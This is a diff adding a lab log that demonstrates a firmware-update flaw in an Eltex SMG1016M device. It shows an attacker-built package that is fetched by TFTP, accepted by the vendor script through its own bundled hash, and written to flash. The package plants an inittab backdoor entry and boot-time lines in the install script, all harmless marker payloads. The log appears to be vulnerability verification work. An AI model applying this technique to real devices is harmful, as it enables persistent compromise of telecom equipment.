@@ -1,0 +1,156 @@
+[    0.016647] CPU0: Spectre v2: firmware did not set auxiliary control register IBE bit, system vulnerable
+[    0.062965] /cpus/cpu@0 missing clock-frequency property
+[    0.063320] /cpus/cpu@1 missing clock-frequency property
+[    0.331156] CPU1: Spectre v2: firmware did not set auxiliary control register IBE bit, system vulnerable
+[    5.557924] pci-host-generic 4010000000.pcie: can't claim ECAM area [mem 0x10000000-0x1fffffff]: address conflict with pcie@10000000 [mem 0x10000000-0x3efeffff]
+[lab] Linux version 6.1.0-50-armmp (debian-kernel@lists.debian.org) (gcc-12 (Debian 12.2.0-14+deb12u1) 12.2.0, GNU ld (GNU Binutils for Debian) 2.40) #1 SMP Debian 6.1.176-1 (2026-07-02)
+[lab] /bin/sh -> busybox; libc: /lib/ld-2.8.so
+================ LAB ENVIRONMENT ================
+[lab] Linux 6.1.0-50-armmp armv7l
+[lab] sha256 of the vendor scripts under test:
+255f2011cb4acc9cd895f400c6d7a116f194469a41a6ed42c6fab511d40dc003  /usr/local/scripts/test_firmware
+63d7b7a9c5cd704773588f652876db19a439ba91608a7aec9a6f464944011f86  /usr/local/scripts/get_firmware
+[lab] running firmware version (/usr/local/version): 3.20.5
+[lab] NAND tools replaced by stand-ins:
+-rwxr-xr-x    1 root     root           248 Jan  1  1970 /usr/sbin/flash_eraseall
+-rwxr-xr-x    1 root     root           529 Jan  1  1970 /usr/sbin/nanddump
+-rwxr-xr-x    1 root     root           604 Jan  1  1970 /usr/sbin/nandwrite
+[lab] crw-r--r--    1 root     root      231,   0 Dec 29 00:59 /dev/smg1016m
+[lab] staged update packages (sha256):
+8079aea7d19b3b3d646b86400c12386675b07fe620ee001cdffcbeccd153d60b  /lab/pkg/poc_badhash_firmware.tar.gz
+570716a2539c151e390b1c9ae267e666f448e1796ad12bab1504284cd77ce4fd  /lab/pkg/poc_firmware.tar.gz
+df9634c82f34836cf55caf414e59d973250363bc3a37bc2dea2c77c01013a52e  /lab/pkg/vendor_firmware.tar.gz
+================ TEST A - network delivery through the vendor downloader ================
+$ get_firmware tftp poc_firmware.tar.gz 192.168.1.1   (attacker TFTP server = QEMU slirp host 192.168.1.1)
+[lab] eth0      Link encap:Ethernet  HWaddr 52:54:00:02:21:01  
+Trying download file 'poc_firmware.tar.gz' from server '192.168.1.1' via tftp
+Firmware downloaded. Testing...
+/usr/local/scripts/test_firmware: Start firmware test...
+df: /tmp: can't find mount point
+Hash correct
+Check firmware version...
+Save uImage. Please wait.
+[lab-nand] flash_eraseall -q /dev/mtd4
+[lab-nand] nandwrite -q -p /dev/mtd4 /tmp/firmware/image/smg1016m_kernel
+[lab-nand]   sha256 of the image written to /dev/mtd4:
+15b4db38ed0d6409c24a659d4c4ca9fc6c58c665e56e3f1d276b700f9dff7311  /tmp/firmware/image/smg1016m_kernel
+15b4db38ed0d6409c24a659d4c4ca9fc6c58c665e56e3f1d276b700f9dff7311  /tmp/nand/mtd4.bin
+[lab-nand] nanddump /dev/mtd4 --length=2204184 --file=/tmp/kernel_tmp (read-back of the stand-in partition)
+Save Ramdisk. Please wait...
+[lab-nand] flash_eraseall -q /dev/mtd5
+[lab-nand] nandwrite -q -p /dev/mtd5 /tmp/firmware/image/smg1016m_initrd
+[lab-nand]   sha256 of the image written to /dev/mtd5:
+d9f99a7fb2f62a3078e5e7289d16e25718087337d527c91d9cea70eb531b24f5  /tmp/firmware/image/smg1016m_initrd
+d9f99a7fb2f62a3078e5e7289d16e25718087337d527c91d9cea70eb531b24f5  /tmp/nand/mtd5.bin
+[lab-nand] nanddump /dev/mtd5 --length=18999243 --file=/tmp/initrd_tmp (read-back of the stand-in partition)
+Save Filesystem. Please wait...
+Save Filesystem-upd. Please wait...
+Firmware installed
+Please reboot
+[lab] get_firmware exit code: 0
+================ TEST B - vendor test_firmware on the attacker-built package (direct) ================
+[lab] files inside the attacker package (tar -xzOf):
+1.0.0
+44169a7ef0a522d5d7e19747321b4ecc  -
+$ test_firmware
+/usr/local/scripts/test_firmware: Start firmware test...
+df: /tmp: can't find mount point
+Hash correct
+Check firmware version...
+Save uImage. Please wait.
+[lab-nand] flash_eraseall -q /dev/mtd4
+[lab-nand] nandwrite -q -p /dev/mtd4 /tmp/firmware/image/smg1016m_kernel
+[lab-nand]   sha256 of the image written to /dev/mtd4:
+15b4db38ed0d6409c24a659d4c4ca9fc6c58c665e56e3f1d276b700f9dff7311  /tmp/firmware/image/smg1016m_kernel
+15b4db38ed0d6409c24a659d4c4ca9fc6c58c665e56e3f1d276b700f9dff7311  /tmp/nand/mtd4.bin
+[lab-nand] nanddump /dev/mtd4 --length=2204184 --file=/tmp/kernel_tmp (read-back of the stand-in partition)
+Save Ramdisk. Please wait...
+[lab-nand] flash_eraseall -q /dev/mtd5
+[lab-nand] nandwrite -q -p /dev/mtd5 /tmp/firmware/image/smg1016m_initrd
+[lab-nand]   sha256 of the image written to /dev/mtd5:
+d9f99a7fb2f62a3078e5e7289d16e25718087337d527c91d9cea70eb531b24f5  /tmp/firmware/image/smg1016m_initrd
+d9f99a7fb2f62a3078e5e7289d16e25718087337d527c91d9cea70eb531b24f5  /tmp/nand/mtd5.bin
+[lab-nand] nanddump /dev/mtd5 --length=18999243 --file=/tmp/initrd_tmp (read-back of the stand-in partition)
+Save Filesystem. Please wait...
+Save Filesystem-upd. Please wait...
+Firmware installed
+Please reboot
+[lab] test_firmware exit code: 0
+[lab] stand-in NAND after the run (what vendor test_firmware handed to nandwrite):
+total 20712
+-rw-r--r--    1 root     root       2204184 Dec 29 01:01 mtd4.bin
+-rw-r--r--    1 root     root      18999243 Dec 29 01:01 mtd5.bin
+15b4db38ed0d6409c24a659d4c4ca9fc6c58c665e56e3f1d276b700f9dff7311  /tmp/nand/mtd4.bin
+d9f99a7fb2f62a3078e5e7289d16e25718087337d527c91d9cea70eb531b24f5  /tmp/nand/mtd5.bin
+[lab] application filesystem (/tmp/fs = mtdblock6 content) after 'Save Filesystem':
+EltexPBX_C300_M823.axf app.tar build cfgmngr clish eltex-smg.mib eltex-smi-actual.mib install libwebs.so mgapp mgapp.sh mod_conf mod_rec msgcore networkd pa_h323 rclnt.tar.gz readme rtpproxy scpapp sngrep snmp snmpd sorm.cfg sorm_3_5_0 sorm_extractor sorm_extractor.sh sorm_starter ssh sshg_log_rotate.sh sshguard swctrl sysmon tracemode update_dhcp webs.tar.gz webspp 
+[lab] attacker-inserted lines now present in /tmp/fs/install:
+19:# --- begin attacker-inserted lines (PoC, not vendor code) ---
+20-echo "[PoC] attacker-controlled line in fs/install executed at boot" > /tmp/poc_marker
+21-# --- end attacker-inserted lines ---
+[lab] backdoor inside the initrd image that was written to /dev/mtd5 (gunzip, then read
+[lab] the ext2 blocks that hold /etc/inittab and /etc/rc.d/poc_backdoor.sh):
+[lab] -rw-r--r--    1 root     root      85737472 Dec 29 01:01 /tmp/mtd5.ext2
+[lab] gunzipped image sha256: ece00528538b8b945c55b86af79edb6457d382f6857c2a5aff4f58c138efdd14  /tmp/mtd5.ext2
+[lab] $ dd if=/tmp/mtd5.ext2 bs=1024 skip=41478 count=2 | grep -a P0:2345    # /etc/inittab
+P0:2345:once:/etc/rc.d/poc_backdoor.sh
+[lab] $ dd if=/tmp/mtd5.ext2 bs=1024 skip=41480 count=1 | grep -a PoC    # /etc/rc.d/poc_backdoor.sh
+# PoC backdoor planted in the initrd root filesystem image (attacker-controlled)
+echo "[PoC] backdoor executed from /etc/rc.d/poc_backdoor.sh" > /tmp/poc_backdoor_marker
+================ TEST C - next boot step: rc.params runs /tmp/fs/install (vendor script + attacker lines) ================
+$ cd /tmp/fs && timeout -t 90 sh ./install   (as rc.params does; vendor BusyBox timeout syntax)
+[  158.054528] compat_xtables: version magic '2.6.22.18 mod_unload ARMv5 ' should be '6.1.0-50-armmp SMP mod_unload modversions ARMv7 p2v8 '
+[  158.084078] xt_geoip: version magic '2.6.22.18 mod_unload ARMv5 ' should be '6.1.0-50-armmp SMP mod_unload modversions ARMv7 p2v8 '
+[lab] install exit code: 0 (124 = stopped by the lab time limit)
+Install filesystem...
+SMG1016M detected. Continue
+touch: /var/log/uauthlog: No such file or directory
+touch: /var/log/sshd_log: No such file or directory
+[lab] marker file written by the attacker lines:
+[PoC] attacker-controlled line in fs/install executed at boot
+================ TEST D - control: same attacker package, but the VENDOR's original image.hash ================
+$ test_firmware
+/usr/local/scripts/test_firmware: Start firmware test...
+df: /tmp: can't find mount point
+Bad Hash
+[lab] test_firmware exit code: 3
+================ TEST E - version gate: 'test_firmware backup' (the pre-check webspp runs first), package version 1.0.0 < 3.20.5 ================
+$ test_firmware backup
+/usr/local/scripts/test_firmware: Get backup state...
+df: /tmp: can't find mount point
+Hash correct
+Check firmware version...
+New firmware Version is greater or equal then current.
+[lab] test_firmware backup exit code: 0
+================ TEST F - control: genuine vendor package ================
+$ test_firmware
+/usr/local/scripts/test_firmware: Start firmware test...
+df: /tmp: can't find mount point
+Hash correct
+Check firmware version...
+Save uImage. Please wait.
+[lab-nand] flash_eraseall -q /dev/mtd4
+[lab-nand] nandwrite -q -p /dev/mtd4 /tmp/firmware/image/smg1016m_kernel
+[lab-nand]   sha256 of the image written to /dev/mtd4:
+15b4db38ed0d6409c24a659d4c4ca9fc6c58c665e56e3f1d276b700f9dff7311  /tmp/firmware/image/smg1016m_kernel
+15b4db38ed0d6409c24a659d4c4ca9fc6c58c665e56e3f1d276b700f9dff7311  /tmp/nand/mtd4.bin
+[lab-nand] nanddump /dev/mtd4 --length=2204184 --file=/tmp/kernel_tmp (read-back of the stand-in partition)
+Save Ramdisk. Please wait...
+[lab-nand] flash_eraseall -q /dev/mtd5
+[lab-nand] nandwrite -q -p /dev/mtd5 /tmp/firmware/image/smg1016m_initrd
+[lab-nand]   sha256 of the image written to /dev/mtd5:
+02108d5ae665823370be53c098ef188fc81734e81aebbcfe1af26593ed5d5f2e  /tmp/firmware/image/smg1016m_initrd
+02108d5ae665823370be53c098ef188fc81734e81aebbcfe1af26593ed5d5f2e  /tmp/nand/mtd5.bin
+[lab-nand] nanddump /dev/mtd5 --length=18954595 --file=/tmp/initrd_tmp (read-back of the stand-in partition)
+Save Filesystem. Please wait...
+Save Filesystem-upd. Please wait...
+Firmware installed
+Please reboot
+[lab] test_firmware exit code: 0
+[lab] attacker lines in /tmp/fs/install after the genuine package: 0
+[lab] stand-in NAND sha256 after the genuine package:
+15b4db38ed0d6409c24a659d4c4ca9fc6c58c665e56e3f1d276b700f9dff7311  /tmp/nand/mtd4.bin
+02108d5ae665823370be53c098ef188fc81734e81aebbcfe1af26593ed5d5f2e  /tmp/nand/mtd5.bin
+[lab] END OF DRIVER
+[lab] driver finished, powering off
+[  198.050144] reboot: Power down
